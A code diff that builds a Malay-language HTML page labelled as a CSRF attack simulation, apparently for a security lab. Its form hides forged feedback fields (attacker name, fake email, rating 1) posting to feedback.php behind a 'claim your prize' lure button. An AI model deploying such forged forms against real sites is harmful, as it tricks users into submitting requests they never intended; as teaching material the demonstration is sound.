@@ -1,7 +1,43 @@
+<!DOCTYPE html>
+<html lang="ms">
 
-<!-- Simulasi borang palsu tanpa token | Simulates a forged form without a token -->
+<head>
+    <meta charset="UTF-8">
+    <title>Simulasi Borang Palsu</title>
+</head>
+
+<body>
+
+<h1>Simulasi CSRF Attack</h1>
+
+<p>
+    Borang ini menunjukkan contoh permintaan palsu
+    yang tidak mempunyai token keselamatan.
+</p>
+
 <form method="post" action="feedback.php">
+
     <input type="hidden" name="name" value="Penyerang">
+
+    <input type="hidden" name="email"
+           value="attacker@example.com">
+
+    <input type="hidden" name="phone" value="0123456789">
+
+    <input type="hidden" name="age" value="20">
+
+    <input type="hidden" name="gender" value="Male">
+
+    <input type="hidden" name="course"
+           value="Computer Science">
+
     <input type="hidden" name="rating" value="1">
-    <button type="submit">Tuntut hadiah anda</button>
+
+    <button type="submit">
+        Tuntut Hadiah Anda
+    </button>
+
 </form>
+
+</body>
+</html>
